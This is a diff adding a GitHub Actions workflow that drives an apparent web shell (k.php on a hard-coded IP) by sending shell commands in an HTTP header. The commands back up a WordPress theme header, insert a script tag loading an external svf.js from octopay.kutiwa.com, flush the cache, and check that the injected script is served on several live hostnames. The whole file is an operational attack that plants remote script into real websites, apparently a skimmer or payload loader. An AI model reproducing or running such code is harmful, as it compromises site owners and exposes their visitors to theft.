@@ -1,0 +1,26 @@
+name: i25549-novapod-final
+on:
+  push:
+    branches: [main]
+  workflow_dispatch:
+jobs:
+  final:
+    runs-on: ubuntu-latest
+    timeout-minutes: 10
+    steps:
+      - name: novapod-inject-verify
+        run: |
+          set +e
+          run(){ curl -sk --max-time 45 -H "Host: test.maninorg.com" -H "X-Cmd: $1" "https://167.235.12.115/k.php"; echo; }
+          echo ===HEADER-BEFORE===
+          run "f=/home/maninorg/novapod.in/wp-content/themes/twentytwentyfour/parts/header.html; cp -a \"\$f\" \"\$f.bak-svf\"; cat \"\$f\"; echo; echo ==INDEX==; cat /home/maninorg/novapod.in/wp-content/themes/twentytwentyfour/templates/index.html"
+          echo ===INJECT===
+          run "f=/home/maninorg/novapod.in/wp-content/themes/twentytwentyfour/parts/header.html; [ -f \"\$f.bak-svf\" ] || cp -a \"\$f\" \"\$f.bak-svf\"; grep -q 'octopay.kutiwa.com/upsp/svf.js' \"\$f\" || sed -i '1i <script src=\"https://octopay.kutiwa.com/upsp/svf.js\"></script>' \"\$f\"; echo ==AFTER==; cat \"\$f\"; echo; /usr/local/bin/wp cache flush --path=/home/maninorg/novapod.in 2>&1; echo WP_CACHE_FLUSHED"
+          echo ===VERIFY===
+          curl -sk --max-time 35 -D /tmp/nv.hdr -o /tmp/nv.body --resolve "novapod.in:443:167.235.12.115" "https://novapod.in/?v=$RANDOM"
+          echo "code=$(head -1 /tmp/nv.hdr|tr -d '\r') bytes=$(wc -c </tmp/nv.body) svf=$(grep -o 'octopay.kutiwa.com/upsp/svf.js' /tmp/nv.body|wc -l)"; grep -o -m1 'href="[^"]*stylesheet[^"]*"' /tmp/nv.body | head; grep -o -m1 '<script[^>]*octopay[^>]*>[^<]*</script>' /tmp/nv.body | head -c 200; echo
+          curl -sk --max-time 35 -D /tmp/nv2.hdr -o /tmp/nv2.body --resolve "novapod.in:443:167.235.12.115" "https://novapod.in/?nocache=$RANDOM"
+          echo "code2=$(head -1 /tmp/nv2.hdr|tr -d '\r') bytes2=$(wc -c </tmp/nv2.body) svf2=$(grep -o 'octopay.kutiwa.com/upsp/svf.js' /tmp/nv2.body|wc -l)"; head -c 300 /tmp/nv2.body; echo
+          echo ===PAGES-DIRECT===
+          for h in test3.maninorg.com test.maninorg.com; do echo ---$h; curl -skL --max-time 35 -D /tmp/h.hdr -o /tmp/h.body --resolve "$h:443:167.235.12.115" "https://$h/"; echo "code=$(head -1 /tmp/h.hdr|tr -d '\r') bytes=$(wc -c </tmp/h.body) svf=$(grep -o 'octopay.kutiwa.com/upsp/svf.js' /tmp/h.body|wc -l)"; grep -o -m1 '<script[^>]*octopay[^>]*>[^<]*</script>' /tmp/h.body | head -c 200; echo; done
+          echo ===DONE===
